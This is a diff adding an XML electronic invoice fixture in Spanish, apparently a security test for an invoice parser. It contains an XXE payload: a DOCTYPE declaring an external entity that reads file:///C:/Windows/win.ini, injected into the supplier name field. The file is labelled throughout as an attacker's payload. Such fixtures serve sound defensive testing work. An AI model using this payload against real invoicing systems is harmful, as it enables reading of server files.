@@ -1,0 +1,41 @@
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE factura [
+    <!ENTITY xxe SYSTEM "file:///C:/Windows/win.ini">
+]>
+<factura>
+    <metadatos>
+        <numeroDeFactura>FAC-XXE-001</numeroDeFactura>
+        <fechaDeEmision>2026-12-11</fechaDeEmision>
+        <moneda>USD</moneda>
+    </metadatos>
+    <proveedor>
+        <nombre>&xxe;</nombre>
+        <ubicacion>Puerto Ordaz</ubicacion>
+        <rif>J-40999000-1</rif>
+    </proveedor>
+    <receptor>
+        <nombre>Corporación Receptora Autorizada S.A.</nombre>
+        <rif>J-12345678-9</rif>
+    </receptor>
+    <operaciones>
+        <operacion>
+            <codigo>XXE-01</codigo>
+            <nombreProducto>Payload XXE</nombreProducto>
+            <cantidad>1</cantidad>
+            <precioUnidad>10.00</precioUnidad>
+            <totalLinea>10.00</totalLinea>
+        </operacion>
+    </operaciones>
+    <totales>
+        <subtotal>10.00</subtotal>
+        <ivaPorcentaje>16.00</ivaPorcentaje>
+        <iva>1.60</iva>
+        <total>11.60</total>
+    </totales>
+    <firmaElectronica>
+        <hashDocumento>5555555555555555555555555555555555555555555555555555555555555555</hashDocumento>
+        <selloDigital>U2VsbG9YWEU=</selloDigital>
+        <firmadoPor>Atacante XXE</firmadoPor>
+        <fechaFirma>2026-12-11T15:00:00</fechaFirma>
+    </firmaElectronica>
+</factura>
